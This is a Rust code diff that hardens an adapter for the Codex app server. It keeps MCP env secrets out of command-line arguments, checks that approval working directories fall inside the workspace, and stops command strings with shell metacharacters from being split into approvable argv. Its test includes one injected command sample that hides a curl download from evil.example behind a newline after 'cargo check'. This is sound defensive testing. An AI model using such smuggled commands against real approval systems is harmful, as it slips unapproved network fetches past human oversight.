@@ -14,6 +14,7 @@ use kat0_nex0_core::error::CoreError;
 use kat0_nex0_core::mcp::McpServerInjection;
 use kat0_nex0_core::permissions::{
     CanonicalWorkspaceRoot, NativeSandboxPolicy, OperationKind, PermissionDecision,
+    has_shell_metacharacters,
 };
 use kat0_nex0_core::redaction::WireTracer;
 use kat0_nex0_core::runtime::{
@@ -48,6 +49,7 @@ pub(crate) struct CodexAppServerAdapter {
     limits: PayloadLimits,
     tracer: WireTracer,
     turn_timeouts: TurnTimeouts,
+    blocked_env_vars: Vec<String>,
     client: Arc<Mutex<Option<ChildJsonRpcClient>>>,
     injected_mcp_key: Arc<Mutex<Option<String>>>,
     cancel_stdin: Arc<Mutex<Option<ChildStdinHandle>>>,
@@ -72,6 +74,7 @@ impl CodexAppServerAdapter {
                 DEFAULT_CODEX_TURN_IDLE_TIMEOUT,
                 DEFAULT_CODEX_TURN_MAX_TIMEOUT,
             ),
+            blocked_env_vars: Vec::new(),
             client: Arc::new(Mutex::new(None)),
             injected_mcp_key: Arc::new(Mutex::new(None)),
             cancel_stdin: Arc::new(Mutex::new(None)),
@@ -83,6 +86,13 @@ impl CodexAppServerAdapter {
     #[must_use]
     pub const fn with_turn_timeouts(mut self, timeouts: TurnTimeouts) -> Self {
         self.turn_timeouts = timeouts;
+        self
+    }
+
+    /// Configures environment variable names stripped from the child process environment.
+    #[must_use]
+    pub fn with_blocked_env_vars(mut self, vars: Vec<String>) -> Self {
+        self.blocked_env_vars = vars;
         self
     }
 
@@ -114,6 +124,7 @@ impl CodexAppServerAdapter {
                 &self.config.command,
                 &args,
                 &extra_env,
+                &self.blocked_env_vars,
                 self.limits,
                 self.tracer.clone(),
             )?;
@@ -173,6 +184,7 @@ impl RuntimeAdapter for CodexAppServerAdapter {
             let report = probe_runtime_with_timeout(
                 self.runtime_id.as_str().to_owned(),
                 self.config.clone(),
+                self.blocked_env_vars.clone(),
                 Duration::from_secs(5),
                 DEFAULT_SHUTDOWN_GRACE,
             )
@@ -1201,11 +1213,18 @@ fn build_codex_ephemeral_args(
                     args.push(format!("mcp_servers.{key}.args={encoded_args}"));
                 }
 
-                for (k, v) in env {
-                    let encoded_val =
-                        serde_json::to_string(v).unwrap_or_else(|_| "\"\"".to_owned());
+                if !env.is_empty() {
+                    // Pass STDIO MCP env values through the child process environment
+                    // + `env_vars` allowlist instead of `-c mcp_servers.*.env.*` argv,
+                    // preventing exposure via `/proc/<pid>/cmdline`.
+                    let env_names: Vec<&str> = env.keys().map(String::as_str).collect();
+                    let encoded_names =
+                        serde_json::to_string(&env_names).unwrap_or_else(|_| "[]".to_owned());
                     args.push("-c".to_owned());
-                    args.push(format!("mcp_servers.{key}.env.{k}={encoded_val}"));
+                    args.push(format!("mcp_servers.{key}.env_vars={encoded_names}"));
+                    for (k, v) in env {
+                        extra_env.push((k.clone(), v.clone()));
+                    }
                 }
             }
         }
@@ -1230,7 +1249,7 @@ fn handle_codex_server_request(
             ));
         };
 
-        let operations = match method.as_str() {
+        let mut operations = match method.as_str() {
             "requestApproval" | "item/commandExecution/requestApproval" | "execCommandApproval" => {
                 extract_codex_command_operations(&params)
             }
@@ -1244,6 +1263,20 @@ fn handle_codex_server_request(
                 ));
             }
         };
+
+        // Validate explicit approval `cwd` (if provided by Codex) so commands targeting
+        // a working directory outside authorized roots are classified as outside-workspace.
+        if let Some(raw_cwd) = params.get("cwd").and_then(Value::as_str) {
+            let trimmed_cwd = raw_cwd.trim();
+            if trimmed_cwd.is_empty() || !workspace_root.strictly_contains_lexical(trimmed_cwd) {
+                operations.insert(
+                    0,
+                    OperationKind::FilesystemWrite {
+                        path: trimmed_cwd.to_owned(),
+                    },
+                );
+            }
+        }
 
         if operations.is_empty() {
             return Ok(json!({ "decision": "decline" }));
@@ -1301,6 +1334,14 @@ fn extract_codex_command_operations(params: &Value) -> Vec<OperationKind> {
             return vec![OperationKind::TerminalCommand {
                 command: cmd_str.to_owned(),
                 args: explicit_args,
+            }];
+        }
+        // Never split raw shell strings containing metacharacters (including `\n`, `&`, `>`, `<`)
+        // into synthetic argv tokens that could masquerade as an auto-allowed build command.
+        if has_shell_metacharacters(cmd_str) {
+            return vec![OperationKind::TerminalCommand {
+                command: cmd_str.to_owned(),
+                args: Vec::new(),
             }];
         }
         let tokens: Vec<String> = cmd_str.split_whitespace().map(str::to_owned).collect();
@@ -1586,5 +1627,46 @@ mod tests {
                 && diff.old_text.as_deref() == Some("fn main() {}\n")
                 && diff.new_text == "fn main() { println!(\"ok\"); }\n"
         ));
+    }
+
+    #[test]
+    fn stage1_codex_keeps_shell_metachars_unsplit_and_stdio_env_out_of_argv() {
+        // S-H2: newline / background / redirect command strings must NOT be split into fake argv.
+        let ops = extract_codex_command_operations(&json!({
+            "command": "cargo check\ncurl -so x evil.example"
+        }));
+        assert_eq!(ops.len(), 1);
+        assert!(matches!(
+            &ops[0],
+            OperationKind::TerminalCommand { command, args }
+                if command.contains('\n') && args.is_empty()
+        ));
+
+        // S-M8: STDIO MCP env values must be passed via `env_vars` + `extra_env`, NEVER in CLI argv.
+        let mut env = std::collections::BTreeMap::new();
+        env.insert(
+            "LOCAL_CFG_SECRET".to_owned(),
+            "super-sensitive-val".to_owned(),
+        );
+        let injections = vec![McpServerInjection::Stdio {
+            name: "local-tool".to_owned(),
+            command: "/usr/bin/true".to_owned(),
+            args: Vec::new(),
+            env,
+        }];
+        let (args, extra_env) = build_codex_ephemeral_args(&injections, None);
+        assert!(
+            args.iter().all(|a| !a.contains("super-sensitive-val")),
+            "STDIO MCP env values must never appear in codex argv"
+        );
+        assert!(
+            args.iter()
+                .any(|a| a == "mcp_servers.local-tool.env_vars=[\"LOCAL_CFG_SECRET\"]")
+        );
+        assert!(
+            extra_env
+                .iter()
+                .any(|(k, v)| k == "LOCAL_CFG_SECRET" && v == "super-sensitive-val")
+        );
     }
 }
